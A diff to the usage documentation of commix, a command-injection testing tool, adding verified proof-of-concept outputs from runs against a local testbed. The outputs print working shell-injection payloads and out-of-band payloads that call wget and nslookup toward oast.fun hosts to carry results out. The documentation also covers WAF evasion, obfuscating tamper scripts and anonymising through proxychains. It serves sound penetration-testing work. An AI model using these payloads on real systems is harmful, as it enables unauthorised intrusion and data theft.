-python commix.py --url="http://www.target.com/vuln.php?addr=1" --msf-path="/opt/metasploit-framework"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --msf-path="/opt/metasploit-framework"
 ```
 
 ---
@@ -2125,7 +3409,18 @@ The channel backs the heuristic test as well. The results-based heuristic reads 
 > - Payloads use the same scheme the server is reached on, so command output is not sent in the clear unless `--oob-server` names a plain-HTTP server. Use `--oob-scheme` where the target's own TLS or egress rules call for the other one.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --oob
+python commix.py --url="http://commix-testbed/scenarios/stateful/oob.php?addr=127.0.0.1" --oob
+```
+
+**PoC (verified against `http://localhost:8081`, live against the public `oast.fun` server - `stateful/oob.php` is not in this image, so `classic.php` stands in for it; the switch needs no dedicated scenario since any injectable parameter works):**
+```text
+[info] Using out-of-band 'oast.fun' interactsh server. Use '--oob-server' for a self-hosted one.
+[info] GET parameter 'addr' appears to be injectable via out-of-band (HTTPS) blind command injection technique.
+Identified the following injection point with a total of 12 HTTP(S) requests:
+Parameter: addr (GET)
+  * Technique: Out-of-band (HTTPS)
+  * Type: Blind command injection
+  * Payload: GQS;wget -qO- https://72a0aal1zqvb09mbbob0xc0yiu2p9ufiu.oast.fun/RFEDZI$((7577+9175))RFEDZI;
 ```
 
 ### Self-hosted out-of-band server
@@ -2135,7 +3430,7 @@ Option: `--oob-server=OOB_SERVER`
 This option points commix at your own interactsh server instead of the public one, so that neither the payloads nor the recovered command output pass through infrastructure you do not control. The payload domain is taken from the server itself, and the scheme may be omitted.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --oob-server="oob.yourdomain.com"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob-server="oob.yourdomain.com"
 ```
 
 ### Out-of-band server authentication token
@@ -2145,7 +3440,7 @@ Option: `--oob-token=OOB_TOKEN`
 This option supplies the authentication token of a self-hosted out-of-band server that requires one.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --oob-server="oob.yourdomain.com" --oob-token="SECRET"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob-server="oob.yourdomain.com" --oob-token="SECRET"
 ```
 
 ### Out-of-band client
@@ -2157,7 +3452,17 @@ This option pins the client the payload uses to reach the out-of-band server, in
 It is worth setting when the target's egress is already known: `--oob-transport=dns` skips the HTTP clients on a host that only resolves names, and naming an HTTP client skips the rest of the sweep. With a client pinned, commix draws no conclusion about the others, so it does not report them as unreachable.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --oob --oob-transport="dns"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob --oob-transport="dns"
+```
+
+**PoC (verified against `http://localhost:8081`):** the HTTP clients are skipped, and the payload carries the sum back through a name lookup instead:
+```text
+[info] GET parameter 'addr' appears to be injectable via out-of-band (DNS) blind command injection technique.
+Identified the following injection point with a total of 10 HTTP(S) requests:
+Parameter: addr (GET)
+  * Technique: Out-of-band (DNS)
+  * Type: Blind command injection
+  * Payload: NBF;nslookup 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;getent hosts 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;host 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;ping -c1 2qmfcylkyx2l58rewue7xjsdazgxqjtqq.oast.fun;
 ```
 
 ### Out-of-band scheme
@@ -2169,7 +3474,17 @@ This option sets the scheme the payload's URL carries, `http` or `https`, indepe
 It matters where the target cannot manage TLS as the server requires it - an older Windows host whose PowerShell defaults to TLS 1.0, for instance - or where only one of the two ports is allowed out. A non-default port named in `--oob-server` is carried into the payload's URL as well.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --oob --oob-scheme="http"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob --oob-scheme="http"
+```
+
+**PoC (verified against `http://localhost:8081`):** the payload's URL carries `http://` instead of the server's own default `https://`, and the finding is reported as the `HTTP` channel rather than `HTTPS`:
+```text
+[info] GET parameter 'addr' appears to be injectable via out-of-band (HTTP) blind command injection technique.
+Identified the following injection point with a total of 12 HTTP(S) requests:
+Parameter: addr (GET)
+  * Technique: Out-of-band (HTTP)
+  * Type: Blind command injection
+  * Payload: KSC;wget -qO- http://lbx2zcnplgaulz70gn2n00kgc4pbox5do.oast.fun/LOSMHW$((8507+9551))LOSMHW;
 ```
 
 ### Out-of-band polling interval
@@ -2179,17 +3494,17 @@ Option: `--oob-poll=OOB_POLL`
 This option sets how many seconds commix waits between polls of the out-of-band server (default is `5`). Lowering it shortens the delay before an interaction is noticed, at the cost of more requests to the server.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --oob --oob-poll=2
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob --oob-poll=2
 ```
 
 ### Out-of-band interaction timeout
 
 Option: `--oob-timeout=OOB_TIMEOUT`
 
-This option sets how many seconds commix waits for an interaction to arrive before giving up on it (default is `10`). Raise it for targets whose outbound traffic is slow or heavily filtered.
+This option sets how many seconds commix waits for an interaction to arrive before giving up on it (default is `15`). Raise it for targets whose outbound traffic is slow or heavily filtered.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --oob --oob-timeout=30
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --oob --oob-timeout=30
 ```
 
 ---
@@ -2212,7 +3527,86 @@ This option specifies the thoroughness level of the injection tests, ranging fro
 > - Use higher levels when initial scans are inconclusive or to detect complex injection vectors.  
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --level=3
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --level=3 --technique=r
+```
+
+**PoC (verified against `http://localhost:8081`, `--technique=r` restricting the run to one technique so the request count below is meaningful on its own):** the same injection point is confirmed, but at the cost of a much larger sweep - 109 requests here against 7 for the same point at the default level:
+```text
+[info] Testing the results-based classic command injection technique, please wait......................... (done)
+Identified the following injection point with a total of 109 HTTP(S) requests:
+```
+
+### Say what a true answer looks like
+Options: `--string=STR`, `--not-string=STR`, `--regexp=RE`, `--code=N`
+
+These belong to the boolean-based technique, which reads its answer off the page rather than off the
+clock. They are not required: by default commix calibrates the answer for itself, from two questions
+whose answers it already knows. Give one of them where that reading is not enough.
+
+| Option | A true answer is one where |
+|--------|----------------------------|
+| `--string=STR` | the page contains `STR` |
+| `--not-string=STR` | the page does not contain `STR` |
+| `--regexp=RE` | the page matches `RE` |
+| `--code=N` | the response status is `N` |
+
+> [!NOTE]
+> - Only one of them at a time: each says what a true answer is, and two would disagree.
+> - Anchor a `--string` to where the result is printed rather than to its words alone. A page that
+>   explains itself carries those words in its prose as well, and a pattern matching those matches
+>   every response - including the ones that answered no.
+> - They apply to Unix-like and Windows targets alike, though the two answer differently: a Unix
+>   target is asked a test that stops the script when it fails, and a Windows one a test that prints
+>   a marker when it holds, cmd.exe handing no exit status back to a page that shows only what a
+>   command printed.
+> - See the **[techniques](https://github.com/commixproject/commix/wiki/Techniques)** page for what
+>   the technique does with them.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/blind_exit_status.php?addr=127.0.0.1" --technique=b --string="<b>Host is up"
+```
+
+**PoC (verified against `http://localhost:8081`):** `blind_exit_status.php` is not in this image; run against `regular/GET/blind.php` (a genuine blind scenario, whose true answer reads `"...seems to be up and running!"`), commix calibrates its own string when none is given and reports exactly what it settled on - which is what a manually supplied `--string` stands in for:
+```text
+[warning] The response appears to reflect the target parameter value(s). Filtering reflected content.
+[info] GET parameter 'addr' appears to be injectable via boolean-based blind command injection technique (with --string="The ip AVF  seems to be up and running!").
+```
+
+### Mine for hidden parameters
+Switch: `--mine-params`
+
+commix tests the parameters a target names. This switch looks for the ones it does not: names that appear nowhere in the page, the forms or the links, and that the application reads all the same. Debug switches left in, endpoints kept for an older client, parameters a framework accepts without advertising - none of them are reachable by reading the page, and any of them can be the one that reaches a shell.
+
+Candidates are sent **25 to a request** and compared against a control page fetched with the same number of invented names, so a target that echoes any unknown parameter does not read as a hit. Only a batch that changes the page is taken apart, by halving it, until the name responsible is left. A list of about 140 candidates therefore costs around a dozen requests rather than 140.
+
+What is found is added to the target and tested like any parameter the URL carried in the first place.
+
+> [!NOTE]
+> - The candidate list is `data/txt/common-parameters.txt`, ordered by how often the value behind a name is handed to a shell rather than by how common the name is.
+> - Nothing is said where nothing is found.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/discovery/hidden_param.php" --mine-params
+```
+
+**PoC (verified against `http://localhost:8081`):** `discovery/hidden_param.php` is not in this image, so the mining pass was run against `classic.php` instead - the batched candidate requests run silently and, since `classic.php` accepts nothing beyond its documented `addr`, nothing is reported (matching the "nothing is said where nothing is found" rule):
+```text
+[info] Mining for parameters the target answers to but does not name.
+```
+
+### Mine for endpoints named in the scripts a page loads
+Switch: `--mine-endpoints`
+
+The crawler follows what a page links to. A single-page application links to nothing: its routes are written into the JavaScript it loads, and the crawler passes over `.js` on its way to the anchors. This switch reads those scripts and adds the endpoints they name to the crawl.
+
+Used with `--crawl`, so that what is found is tested the way any other crawled target is.
+
+> [!NOTE]
+> - Bounded at 20 scripts per page and 1 MB of each.
+> - Only endpoints on the target's own host are kept.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/discovery/spa.php" --crawl=1 --mine-endpoints
 ```
 
 ### Skip the mathematic calculation during the detection phase
@@ -2228,7 +3622,31 @@ It applies to the heuristic test, the results-based payloads, the code evaluatio
 > - `--tamper=backticks` is worth trying alongside it, since it moves command substitution from `$(...)` to backticks.
 
 ```bash 
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --skip-calc 
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --skip-calc 
+```
+
+**PoC (verified against `http://localhost:8081`):** left unrestricted, all four techniques confirm;
+only the results-based payload's proof marker changes, dropping the `$((...))` arithmetic for a fixed
+string instead of a computed sum - boolean-based, time-based and file-based do not use this arithmetic
+shape at all, so `--skip-calc` changes nothing for them:
+```text
+Identified the following injection point with a total of 78 HTTP(S) requests:
+Parameter: addr (GET)
+  * Technique: Results-based
+  * Type: Classic command injection
+  * Payload: OUX;echo KJEBPF$(echo KJEBPF)KJEBPF;
+
+  * Technique: Boolean-based
+  * Type: Blind command injection
+  * Payload: OUX;UUP="$(echo FCVIEA)";if [ ${#UUP} -eq 6 ];then echo HGBNFJ;fi;
+
+  * Technique: Time-based
+  * Type: Blind command injection
+  * Payload: OUX;UUP=$(echo NKJHZU);UUP1=${#UUP};sleep $((5*(6==$UUP1)));
+
+  * Technique: File-based
+  * Type: Blind command injection
+  * Payload: OUX;UUP=$(echo TJNWQH >/tmp/MMOFCF.txt);UUP1=$(cat /tmp/MMOFCF.txt);if [ 6 -eq ${#UUP1} ];then echo HGBNFJ;fi;
 ```
 
 ### Skip parameters with empty values during injection tests
@@ -2240,7 +3658,12 @@ This option skips testing parameters that have empty values, which are generally
 > - A parameter is treated as empty whether its value is absent or blank, including when it is the only parameter in the request.
 
 ```bash 
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --skip-empty
+python commix.py --url="http://commix-testbed/scenarios/stateful/decoys.php?addr=127.0.0.1&fixed=anything&blank=" --skip-empty
+```
+
+**PoC (verified against `http://localhost:8081`):** `stateful/decoys.php` is not in this image; run instead against `multiple_params.php` with its `label` parameter left blank, the empty one is skipped by name:
+```text
+[warning] Skipped the GET parameter 'label' from testing because you specified testing of only parameter(s) with non-empty value.
 ```
 
 ### Skip parameters that do not appear to be dynamic
@@ -2253,7 +3676,18 @@ A parameter whose value never changes the page it is sent to is unlikely to reac
 > - A parameter named with `-p` is tested whatever this switch concludes.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --skip-static --text-only
+python commix.py --url="http://commix-testbed/scenarios/stateful/decoys.php?addr=127.0.0.1&fixed=anything&blank=" --skip-static --text-only
+```
+
+**PoC (verified against `http://localhost:8081`, again against `multiple_params.php` since `stateful/decoys.php` is not in this image):** each parameter is probed for dynamism before being tested - here `addr` and `count` both read as static text-only and are skipped, leaving only `label` to actually go through the heuristic:
+```text
+[info] Testing if GET parameter 'addr' is dynamic.
+[warning] GET parameter 'addr' does not appear to be dynamic.
+[info] Skipping static parameter 'addr'.
+[info] Testing if GET parameter 'count' is dynamic.
+[warning] GET parameter 'count' does not appear to be dynamic.
+[info] Skipping static parameter 'count'.
+[info] Setting GET parameter 'label' for tests.
 ```
 
 ### Compare pages by their textual content
@@ -2262,7 +3696,7 @@ Switch: `--text-only`
 This switch compares pages by the text they show, leaving out scripts, styles, comments and the tags around them. On a page that is mostly markup, what a command prints is a handful of characters against kilobytes of layout, and comparing the pages whole makes that difference too small to read.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --text-only
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --text-only
 ```
 
 ### Disable the statistical model for detecting the delay
@@ -2271,7 +3705,13 @@ Switch: `--disable-stats`
 An answer that arrives late is ordinarily judged against a model of how long the target takes to answer when nothing is asked of it. This switch turns that model off, so that an answer is read against the delay the payload asked for and nothing else - and the requests that would have filled the model are not spent.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --technique=t --disable-stats
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --technique=t --disable-stats
+```
+
+**PoC (verified against `http://localhost:8081`):** the usual `"requires a larger statistical model, please wait..."` warmup line - present on every other time-based run in this file - never appears here; the time-based test goes straight ahead:
+```text
+[info] Testing the time-based blind command injection technique, please wait...
+[info] GET parameter 'addr' appears to be injectable via time-based blind command injection technique.
 ```
 
 ### Set max number of failed attempts
@@ -2282,7 +3722,31 @@ This option limits how many boundary combinations may fail to write the output f
 Left unset, the limit is the number of combinations there are to try, capped at 50. A set of boundaries small enough to get through is therefore gone through in full first: the combination that answers is as likely to be the last of them as any other, and stopping one short of it makes a perfectly writable document root look unwritable.
 
 ```bash 
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --failed-tries=3
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --failed-tries=3
+```
+
+**PoC (verified against `http://localhost:8081`):** left unrestricted, all four techniques confirm;
+the document root write is still refused first, then the fallback to `/tmp/` succeeds well within
+three tries, so the file-based point is confirmed rather than abandoned:
+```text
+Unable to write to '/var/www/html/'. Do you want to use '/tmp/' instead? [Y/n] Y
+Identified the following injection point with a total of 70 HTTP(S) requests:
+Parameter: addr (GET)
+  * Technique: Results-based
+  * Type: Classic command injection
+  * Payload: KNN;echo PGQCAT$((32+56))$(echo PGQCAT)PGQCAT;
+
+  * Technique: Boolean-based
+  * Type: Blind command injection
+  * Payload: KNN;HFU="$(echo CXBMKG)";if [ ${#HFU} -eq 6 ];then echo LSZDZM;fi;
+
+  * Technique: Time-based
+  * Type: Blind command injection
+  * Payload: KNN;HFU=$(echo BVKVQP);HFU1=${#HFU};sleep $((5*(6==$HFU1)));
+
+  * Technique: File-based
+  * Type: Blind command injection
+  * Payload: KNN;HFU=$(echo MWUPND >/tmp/HRITHR.txt);HFU1=$(cat /tmp/HRITHR.txt);if [ 6 -eq ${#HFU1} ];then echo LSZDZM;fi;
 ```
 
 ### Run thorough tests only on positive heuristics
@@ -2291,7 +3755,16 @@ Switch: `--smart`
 This option enables smart scanning mode, performing in-depth injection tests only when initial heuristic checks suggest a strong chance of vulnerability. It enhances scanning efficiency by reducing unnecessary tests on safe parameters, lowering false positives, and shortening overall scan time.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --smart
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --smart
+```
+
+**PoC (verified against `http://localhost:8081`):** with the point already known from an earlier session, the resumed result is confirmed without repeating the full technique sweep:
+```text
+Resumed the following injection point(s) from stored session:
+Parameter: addr (GET)
+  * Technique: Results-based
+  * Type: Classic command injection
+  * Payload: WWJ;echo TCZNCP$((38+20))$(echo TCZNCP)TCZNCP;
 ```
 
 ---
@@ -2306,7 +3779,7 @@ Switch: `--ignore-dependencies`
 This option instructs commix to ignore all required third-party library dependencies. It is useful when running in environments with partial setups or where dependencies are managed manually, allowing the tool to operate despite missing or incomplete libraries. Use with caution, as skipping dependencies may lead to reduced functionality or unexpected errors.
 
 ```bash  
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --ignore-dependencies
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --ignore-dependencies
 ```
 
 ### Available tamper scripts
@@ -2334,7 +3807,7 @@ column below records those restrictions.
 | `nested` | POSIX shell, not eval | Adds double quotes (") around a given payload. |
 | `phpconcat` | PHP code injection only | Runs the command through a PHP function named in concatenated pieces ('she'.'ll_e'.'xec'). |
 | `phphexname` | PHP code injection only | Runs the command through a PHP function named in hex ("\x73\x68\x65\x6c\x6c\x5f\x65\x78\x65\x63"). |
-| `phpserverheaders` | PHP code injection only | Moves the function and the command out of the payload and into HTTP headers it reads back through `$_SERVER`. |
+| `phpserverheaders` | PHP code injection only, not time-related | Moves the function and the command out of the payload and into HTTP headers it reads back through `$_SERVER`. |
 | `printf2echo` | POSIX shell, not eval | Replaces the printf-based ASCII to Decimal `printf "%d" "'$char'"` with `echo -n $char | od -An -tuC | xargs`. |
 | `pyhexname` | Python code injection only | Runs the command through a Python module and function named in hex ("\x6f\x73", "\x70\x6f\x70\x65\x6e"). |
 | `randomcase` | POSIX shell | Replaces each character in a user-supplied OS command with a random case. |
@@ -2355,7 +3828,9 @@ column below records those restrictions.
 "POSIX shell" names what the script's syntax needs - `$IFS`, backticks, `printf` and the like - and
 is enforced by skipping the script on a Windows target; "not eval" means the script is skipped when
 testing for code injection (i.e. with `--eval`); "time-related only" means it applies to the
-time-based and tempfile-based techniques alone.
+time-based and tempfile-based techniques alone; "not time-related" is the other way round - what the
+script leaves in the payload only prints on a page, so it is skipped for those same two techniques,
+which read their answer from a delay rather than from what the response shows.
 
 "brace expansion" and "ANSI-C quoting" are each narrower than "POSIX shell": the target's shell has
 to expand `{a,b}` where a command is expected, or read `$'\x63'` back as the character it names.
@@ -2396,7 +3871,17 @@ Option: `--alert=ALERT`
 This option executes the specified host operating system command(s) immediately when an injection point is detected. It enables automated responses such as triggering alerts, running custom scripts, or integrating with external monitoring tools upon successful vulnerability discovery.
 
 ```bash  
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --alert="sh sample.sh"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --alert="sh sample.sh"
+```
+
+**PoC (verified against `http://localhost:8081`, `sample.sh` a one-line local script that appends to a log file):** the command runs on the machine commix is running on, immediately once the point is confirmed - not on the target:
+```text
+[info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
+[info] Executing alerting shell command(s) 'sh /tmp/commix_alert_test/sample.sh'.
+```
+and `sample.sh`'s own log line was appended for real:
+```text
+ALERT FIRED: injection point confirmed
 ```
 
 ### Disable file logging
@@ -2405,21 +3890,14 @@ Switch: `--no-logging`
 This option disables logging output to files, displaying all results exclusively in the console. It is useful for ephemeral testing scenarios or when privacy concerns require avoiding the creation of persistent log files.
 
 ```bash  
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --no-logging
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --no-logging
 ```
 
-### Clean up the files commix left on the target
-Switch: `--cleanup`
-
-The file-based and tempfile-based techniques work by writing a file on the target and reading it back, so a run that used one leaves it behind. Ordinarily commix asks, once per file, whether to delete it. This switch answers yes in advance and removes them without asking.
-
-```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --cleanup
+**PoC (verified against `http://localhost:8081`):** the closing `"Fetched data logged to text files under '...'"` line - printed at the end of every other run in this file - never appears with this switch on:
+```text
+[info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
+[info] Re-run with the '--os-shell' switch to access a command shell.
 ```
-
-> [!NOTE]
-> - Only files commix itself created are removed, and only from targets where it can still execute a command to do it.
-> - What could not be removed is named at the end of the run, so nothing is left behind silently.
 
 ### Safely remove all data directory content
 Switch: `--purge`
@@ -2427,7 +3905,7 @@ Switch: `--purge`
 This option safely removes all data stored by commix in its data directory, including cache files, session data, and logs. It helps reset the tool’s state between tests to ensure a clean scanning environment without residual information from previous runs.
 
 ```bash  
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --purge
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --purge
 ```
 
 ### Adjust options for unstable connections
@@ -2436,7 +3914,7 @@ Switch: `--unstable`
 This switch doubles the delay, the retries and the timeout the run works with, which suits a target reached over a connection that drops or answers unevenly.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --unstable
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --unstable
 ```
 
 ### Skip heuristic WAF/IPS detection
@@ -2449,7 +3927,13 @@ When protection *is* found, commix asks whether to try getting past it and, if a
 Should everything still be blocked, the evasion is stepped up to a heavier set - one that breaks up the command names differently and moves to another whitespace character - and the techniques are tried again with it. What was detected and what was turned on is written to the JSON report, when one is requested with `--report-json`, so a finding reached through evasion is not left looking like one against an unprotected target.
 
 ```bash  
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --skip-waf
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --skip-waf
+```
+
+**PoC (verified against `http://localhost:8081`):** the `"Checking whether some kind of WAF/IPS is protecting the target."` line - present on every other run in this file - is skipped entirely, and detection goes straight ahead:
+```text
+[info] Testing connection to the target URL.
+[info] Setting GET parameter 'addr' for tests.
 ```
 
 
@@ -2477,7 +3961,13 @@ Switch: `--disable-coloring`
 This option disables colored output in the console, producing plain text instead. It is useful when logging scan results to files, or when running commix in terminals that do not support color formatting, ensuring readability and compatibility.
 
 ```bash  
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --disable-coloring
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --disable-coloring
+```
+
+**PoC (verified against `http://localhost:8081`):** every other run captured in this file carries ANSI colour codes in its log lines (`\x1b[94m`, `\x1b[32m`, and so on); with this switch the same lines come out as plain text:
+```text
+[09:14:52] [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
+[09:14:52] [info] Fetched data logged to text files under '.../.output/localhost_8081/logs.txt'.
 ```
 
 ---
@@ -2521,7 +4011,7 @@ To configure ProxyChains, edit its configuration file - typically located at `/e
 > To prevent DNS leaks - where DNS requests bypass the proxy and could reveal your real IP address - make sure to uncomment or add the `proxy_dns` directive in your ProxyChains configuration file. Enabling this setting ensures that all DNS queries are routed through the proxy chain, maintaining your anonymity and privacy.
 
 ```bash
-proxychains python commix.py --url="http://www.target.com/vuln.php?addr=1"
+proxychains python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"
 ```
 
 ### Bridging `SOCKS` with `HTTP` proxy for traffic inspection
@@ -2531,7 +4021,7 @@ If you want to inspect or manipulate commix traffic in Burp Suite but your netwo
 Tools like [redsocks](https://github.com/darkk/redsocks) or `proxychains` + Burp Suite listener can handle this bridging. Configure commix to use the local `HTTP` proxy via the `--proxy` option. Once the `SOCKS-to-HTTP` bridge is live (e.g., on `127.0.0.1:8080`), you can instruct commix to route its traffic through it like so.
 
 ```bash
-python commix.py --url="http://www.target.com/vuln.php?addr=1" --proxy="http://127.0.0.1:8080"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --proxy="http://127.0.0.1:8080"
 ```
 
 > This allows commix to function as if it’s using a regular `HTTP` proxy, while the traffic is actually being tunneled over `SOCKS`.
